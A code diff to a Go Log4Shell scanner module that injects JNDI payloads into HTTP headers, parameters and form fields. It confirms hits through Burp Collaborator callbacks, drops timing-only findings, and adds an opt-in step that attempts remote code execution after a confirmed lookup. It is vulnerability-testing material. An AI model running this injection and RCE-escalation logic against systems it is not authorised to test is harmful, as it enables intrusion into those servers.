@@ -51,21 +51,21 @@
 // from no vulnerability at all) -- only a logged interaction on the
 // collaborator/interactsh side is conclusive.
 //
-// TestHeaders/TestParams now take an optional oob.Confirmer
-// (internal/oob) -- when the caller has a real one wired up (bbtool's
-// own Burp MCP integration, internal/mcpclient.BurpOOBConfirmer, when
-// the scan's BurpMCPAddr is configured and reachable), a timing hit is
-// no longer reported on its own: this package re-fires the SAME
-// technique at a real Collaborator-generated host instead of the
-// blackhole address, and only reports a finding once that's resolved
-// one way or the other -- Critical/Exploited:true on a real logged
-// interaction, or suppressed entirely (not even reported) when no
-// interaction arrives, since a negative real-OOB result is strong
-// evidence the timing signal was noise. Only when no confirmer is
-// configured at all does this fall back to today's honest timing-only
-// hedge (Medium/Exploited:false) -- confirmed live (2026-09-08) that a
-// real Collaborator check can definitively clear a timing-flagged
-// finding that looked identical to a real one on timing alone.
+// TestHeaders/TestParams take an optional oob.Confirmer (internal/oob).
+// A timing hit is NEVER reported on its own -- this is OOB-confirm-or-
+// drop, exactly like cmdinjection/xxe/ssrf's testBlindOOB. When the
+// caller has a real confirmer wired up (bbtool's own Burp MCP
+// integration, internal/mcpclient.BurpOOBConfirmer, when the scan's
+// BurpMCPAddr is configured and reachable), this package re-fires the
+// SAME technique at a real Collaborator-generated host instead of the
+// blackhole address, and reports a finding ONLY on a real logged
+// interaction (Critical/Exploited:true); a negative result, or an
+// unreachable provider, is suppressed. When NO confirmer is configured
+// at all, there is nothing that can confirm the hit, so NOTHING is
+// reported -- the old Medium/Exploited:false timing-only hedge was a
+// false-positive class (confirmed live, 2026-09-08: the signal cannot
+// discriminate log4j from unrelated network behavior) and is gone; the
+// timing observation survives only on the live-log channel.
 package log4shell
 
 import (
@@ -80,16 +80,19 @@ import (
 	"bbtool/internal/htmlform"
 	"bbtool/internal/httpproxy"
 	"bbtool/internal/oob"
+	"bbtool/internal/ratelimit"
 	"bbtool/internal/rawreq"
 )
 
 const (
 	SeverityCritical = "critical"
-	// SeverityMedium is what an unconfirmed blackhole-timing hit gets:
-	// the technique can't tell "real JNDI lookup" apart from "some
+	// SeverityMedium is retained for the severity vocabulary (and tests);
+	// this module no longer EMITS a Medium finding, because an unconfirmed
+	// blackhole-timing hit can't tell "real JNDI lookup" apart from "some
 	// unrelated network-layer behavior touched this header" (see the
-	// package doc comment's 2026-09-08 finding), so severity reflects
-	// that ambiguity rather than Log4Shell's worst-case impact.
+	// package doc comment's 2026-09-08 finding) and is therefore dropped,
+	// never hedged -- the only persisted finding is the Critical OOB-
+	// confirmed one.
 	SeverityMedium = "medium"
 )
 
@@ -154,7 +157,7 @@ func newClient(ctx context.Context, timeout time.Duration) *http.Client {
 	httpproxy.Apply(ctx, transport)
 	return &http.Client{
 		Timeout:   timeout,
-		Transport: transport,
+		Transport: ratelimit.WrapTransport(ctx, transport),
 		CheckRedirect: func(req *http.Request, via []*http.Request) error {
 			if len(via) >= 5 {
 				return http.ErrUseLastResponse
@@ -256,36 +259,69 @@ func absDuration(d time.Duration) time.Duration {
 
 // resolveTimingHit decides what a double-confirmed timing hit at
 // location actually becomes, given confirmer (nil when no OOB
-// provider is configured for this scan):
-//   - confirmer == nil: today's honest timing-only hedge, unconditionally
-//     (Medium/Exploited:false) -- (finding, true).
+// provider is configured for this scan).
+//
+// A blackhole-timing hit is NEVER a finding on its own. This exact
+// signal has no discriminating power for log4j: a WAF/security-scanner
+// egress check, unrelated SSRF-prone code, or reverse-proxy hostname
+// validation reproduces it with no vulnerable Log4j anywhere in the path
+// (confirmed live, 2026-09-08). So this module is OOB-confirm-or-drop,
+// exactly like cmdinjection/xxe/ssrf's own testBlindOOB: the ONLY thing
+// it ever persists as a Finding is a real, Collaborator-logged
+// interaction (buildConfirmedFinding, Critical/Exploited:true).
+//
+//   - confirmer == nil (no OOB provider wired): nothing is reportable --
+//     the timing observation is sent to the live-log channel only and
+//     (nil, false) is returned. The old Medium/Exploited:false timing-
+//     only hedge was a false-positive class and is gone.
 //   - confirmer set, sendOOB triggers a REAL logged interaction:
 //     (Critical/Exploited:true finding with real evidence, true).
-//   - confirmer set, no interaction arrives: (nil, false) -- SUPPRESSED,
-//     not even reported. A negative real-OOB result is stronger
-//     evidence than the timing signal itself that this was noise
-//     (confirmed live, 2026-09-08), so this is deliberately more than
-//     just "downgrade severity further" -- the finding is dropped.
-//   - confirmer set but unreachable/erroring (Burp closed, etc.): falls
-//     back to the timing-only hedge rather than silently dropping a
-//     real signal because of an unrelated infrastructure problem --
-//     (finding, true).
+//   - confirmer set, no interaction arrives: (nil, false) -- SUPPRESSED.
+//   - confirmer set but unreachable/erroring (Burp closed, etc.):
+//     nothing can be confirmed, so (nil, false) -- the timing signal is
+//     logged, never persisted, since it has no standalone evidentiary
+//     value to fall back to.
 //
 // The bool return tells the caller whether to stop searching this
-// location/template combination (true) or keep trying other templates
-// (false, only on the suppressed case).
-func resolveTimingHit(ctx context.Context, confirmer oob.Confirmer, location, payload, targetURL, rawReq string, baseElapsed, e1, e2 time.Duration, sendOOB func(host string) error) (*Finding, bool) {
+// location/template combination (true, only on a confirmed finding) or
+// keep trying other templates (false).
+func resolveTimingHit(ctx context.Context, confirmer oob.Confirmer, agg *AggressiveConfig, location, tmpl, payload, targetURL, rawReq string, baseElapsed, e1, e2 time.Duration, fire func(value string) error, onAttempt func(string)) (*Finding, bool) {
+	timingNote := fmt.Sprintf("timing anomaly in %s (baseline=%s, injected=%s/%s)", location, baseElapsed.Round(time.Millisecond), e1.Round(time.Millisecond), e2.Round(time.Millisecond))
 	if confirmer == nil {
-		f := buildFinding(location, payload, targetURL, rawReq, baseElapsed, e1, e2)
-		return &f, true
+		if onAttempt != nil {
+			onAttempt(timingNote + " -- no OOB provider configured, so this cannot be confirmed as Log4Shell (timing alone has no discriminating power for log4j); not reporting")
+		}
+		return nil, false
+	}
+	// sendOOB re-fires THIS location/template's JNDI payload with the
+	// blackhole address swapped for a real, Confirmer-minted callback host,
+	// so a genuine lookup produces a real logged DNS/LDAP interaction.
+	sendOOB := func(host string) error {
+		return fire(fmt.Sprintf(tmpl, host, blackholePort))
 	}
 	confirmed, detail, err := confirmer.Confirm(ctx, sendOOB)
 	if err != nil {
-		f := buildFinding(location, payload, targetURL, rawReq, baseElapsed, e1, e2)
-		return &f, true
+		if onAttempt != nil {
+			onAttempt(timingNote + " -- OOB provider unreachable (" + err.Error() + "); cannot confirm, not reporting")
+		}
+		return nil, false
 	}
 	if !confirmed {
 		return nil, false
+	}
+	// The JNDI lookup is now genuinely confirmed (a real OOB callback for
+	// the Confirmer-minted host arrived -- proof the server evaluated the
+	// expression and attempted the outbound connection). When the operator
+	// opted into aggressive exploitation, escalate that proven-reachable
+	// lookup to a real, BENIGN code-execution proof before settling for the
+	// lookup-only finding. A blocked/failed escalation (the COMMON case on a
+	// modern JDK, which refuses remote codebase classloading by default)
+	// falls back to the unchanged JNDI-confirmed finding -- it never
+	// downgrades, loosens, or fabricates RCE.
+	if agg != nil {
+		if rf := attemptRCE(ctx, confirmer, agg, location, tmpl, payload, targetURL, rawReq, fire, onAttempt); rf != nil {
+			return rf, true
+		}
 	}
 	f := buildConfirmedFinding(location, payload, targetURL, rawReq, detail)
 	return &f, true
@@ -297,7 +333,7 @@ func resolveTimingHit(ctx context.Context, confirmer oob.Confirmer, location, pa
 // when confirmer is available, a hit that resolves to "suppressed"
 // (no real OOB interaction) doesn't stop the search; other templates/
 // headers keep being tried.
-func TestHeaders(ctx context.Context, pageURL string, confirmer oob.Confirmer, onAttempt func(string)) []Finding {
+func TestHeaders(ctx context.Context, pageURL string, confirmer oob.Confirmer, agg *AggressiveConfig, onAttempt func(string)) []Finding {
 	client := newClient(ctx, minTimingGap+10*time.Second)
 	plainFetch := func() (time.Duration, string, error) {
 		return timedRequest(ctx, client, http.MethodGet, pageURL, nil, "", "")
@@ -335,11 +371,11 @@ func TestHeaders(ctx context.Context, pageURL string, confirmer oob.Confirmer, o
 			if onAttempt != nil && confirmer != nil {
 				onAttempt("timing hit in header " + headerName + " -- verifying with a real OOB callback before reporting")
 			}
-			sendOOB := func(host string) error {
-				_, _, err := timedRequest(ctx, client, http.MethodGet, pageURL, nil, headerName, fmt.Sprintf(tmpl, host, blackholePort))
+			fire := func(value string) error {
+				_, _, err := timedRequest(ctx, client, http.MethodGet, pageURL, nil, headerName, value)
 				return err
 			}
-			finding, stop := resolveTimingHit(ctx, confirmer, "header "+headerName, payload, pageURL, rawReq, baseElapsed, e1, e2, sendOOB)
+			finding, stop := resolveTimingHit(ctx, confirmer, agg, "header "+headerName, tmpl, payload, pageURL, rawReq, baseElapsed, e1, e2, fire, onAttempt)
 			if !stop {
 				continue // suppressed: a real OOB check found no interaction -- keep trying other templates/headers
 			}
@@ -351,7 +387,7 @@ func TestHeaders(ctx context.Context, pageURL string, confirmer oob.Confirmer, o
 
 // TestParams mirrors TestHeaders for query parameters and (if form is
 // non-nil) form fields.
-func TestParams(ctx context.Context, pageURL string, form *htmlform.Form, confirmer oob.Confirmer, onAttempt func(string)) []Finding {
+func TestParams(ctx context.Context, pageURL string, form *htmlform.Form, confirmer oob.Confirmer, agg *AggressiveConfig, onAttempt func(string)) []Finding {
 	client := newClient(ctx, minTimingGap+10*time.Second)
 	u, err := url.Parse(pageURL)
 	if err != nil || u.Scheme == "" {
@@ -392,18 +428,18 @@ func TestParams(ctx context.Context, pageURL string, form *htmlform.Form, confir
 			if targetStillVolatile(baseElapsed, minTimingGap, plainFetch) {
 				continue // whole target still slow right now -- see TestHeaders' identical guard
 			}
-			sendOOB := func(host string) error {
+			fire := func(value string) error {
 				oobVals := url.Values{}
 				for k, v := range u.Query() {
 					oobVals[k] = v
 				}
-				oobVals.Set(name, fmt.Sprintf(tmpl, host, blackholePort))
+				oobVals.Set(name, value)
 				oobURL := *u
 				oobURL.RawQuery = oobVals.Encode()
 				_, _, err := timedRequest(ctx, client, http.MethodGet, oobURL.String(), nil, "", "")
 				return err
 			}
-			finding, stop := resolveTimingHit(ctx, confirmer, "parameter "+name, payload, testURL.String(), rawReq, baseElapsed, e1, e2, sendOOB)
+			finding, stop := resolveTimingHit(ctx, confirmer, agg, "parameter "+name, tmpl, payload, testURL.String(), rawReq, baseElapsed, e1, e2, fire, onAttempt)
 			if !stop {
 				continue
 			}
@@ -474,16 +510,16 @@ func TestParams(ctx context.Context, pageURL string, form *htmlform.Form, confir
 			if targetStillVolatile(baseFormElapsed, minTimingGap, plainFormFetch) {
 				continue // whole target still slow right now -- see TestHeaders' identical guard
 			}
-			sendOOB := func(host string) error {
+			fire := func(value string) error {
 				oobAttempt := url.Values{}
 				for k, v := range baseline {
 					oobAttempt[k] = v
 				}
-				oobAttempt.Set(in.Name, fmt.Sprintf(tmpl, host, blackholePort))
+				oobAttempt.Set(in.Name, value)
 				_, _, err := timedRequest(ctx, client, method, actionURL, strings.NewReader(oobAttempt.Encode()), "", "")
 				return err
 			}
-			finding, stop := resolveTimingHit(ctx, confirmer, "form field "+in.Name, payload, actionURL, rawReq, baseFormElapsed, e1, e2, sendOOB)
+			finding, stop := resolveTimingHit(ctx, confirmer, agg, "form field "+in.Name, tmpl, payload, actionURL, rawReq, baseFormElapsed, e1, e2, fire, onAttempt)
 			if !stop {
 				continue
 			}
@@ -544,44 +580,14 @@ func timedRequest(ctx context.Context, client *http.Client, method, targetURL st
 	return elapsed, rawReq, nil
 }
 
-func buildFinding(location, payload, targetURL, rawReq string, baseElapsed, e1, e2 time.Duration) Finding {
-	return Finding{
-		Title: "Unconfirmed outbound-connection timing anomaly via " + location + " (possible Log4Shell/JNDI, needs OOB confirmation)",
-		// Exploited deliberately false, and severity deliberately NOT
-		// Critical: this is a connection-timeout side-channel, not a
-		// callback proof, and (confirmed live against a real target,
-		// 2026-09-08) it has no discriminating power for log4j
-		// specifically -- see the package doc comment. A double-
-		// reproduced delay only proves *something* in the request path
-		// tried to open an outbound connection using the injected
-		// value; it's equally consistent with a WAF/security-scanner
-		// egress check, unrelated SSRF-prone code, or reverse-proxy
-		// hostname validation that has nothing to do with Log4j. Rate
-		// this Medium (worth investigating, not a confirmed Critical)
-		// until a real OOB collector shows an actual interaction.
-		Severity: SeverityMedium, Exploited: false,
-		Description: fmt.Sprintf("Setting %s to %q made the response consistently take longer than a baseline (%s) -- "+
-			"reproduced twice in a row with a fresh request each time. This points the injected value at a reserved, "+
-			"unroutable address (%s), so *something* in the request path attempted an outbound connection using it and "+
-			"blocked on a connection timeout. That is consistent with the mechanism behind CVE-2021-44228 (Log4Shell), "+
-			"but it is NOT specific to it: a WAF/security-scanner egress check, an unrelated SSRF-prone code path, or "+
-			"reverse-proxy hostname validation would reproduce this exact signal with no vulnerable Log4j anywhere in "+
-			"the path. Re-testing with a real OOB domain (e.g. a Burp Collaborator/interactsh subdomain) in place of "+
-			"the reserved address will NOT rule this out by itself -- a genuinely vulnerable lookup to a live listener "+
-			"also completes fast, indistinguishable from a non-vulnerable app. The only conclusive confirmation is an "+
-			"actual DNS/LDAP interaction logged on the collaborator/interactsh side for that subdomain. Do not treat "+
-			"this as confirmed RCE, or even confirmed Log4Shell, without that.",
-			location, payload, baseElapsed.Round(time.Millisecond), blackholeAddr),
-		Evidence: fmt.Sprintf("baseline=%s, injected(1st)=%s, injected(2nd)=%s", baseElapsed.Round(time.Millisecond), e1.Round(time.Millisecond), e2.Round(time.Millisecond)),
-		URL:      targetURL, RawRequest: rawReq,
-	}
-}
-
 // buildConfirmedFinding is what a timing hit becomes once a REAL,
-// Collaborator-logged interaction confirms it -- unlike buildFinding's
-// deliberately hedged timing-only result, this is genuine proof the
-// server made an outbound DNS/LDAP/RMI connection attempt using the
-// injected JNDI payload, so severity/Exploited reflect that directly.
+// Collaborator-logged interaction confirms it -- the ONLY thing this
+// module ever persists as a Finding. It is genuine proof the server made
+// an outbound DNS/LDAP/RMI connection attempt using the injected JNDI
+// payload, so severity/Exploited reflect that directly. A bare timing
+// anomaly with no such interaction is dropped (see resolveTimingHit),
+// not hedged into a Medium finding, because it has no discriminating
+// power for log4j on its own.
 func buildConfirmedFinding(location, payload, targetURL, rawReq, interactionDetail string) Finding {
 	return Finding{
 		Title:    "Log4Shell/JNDI injection CONFIRMED via real OOB callback in " + location,
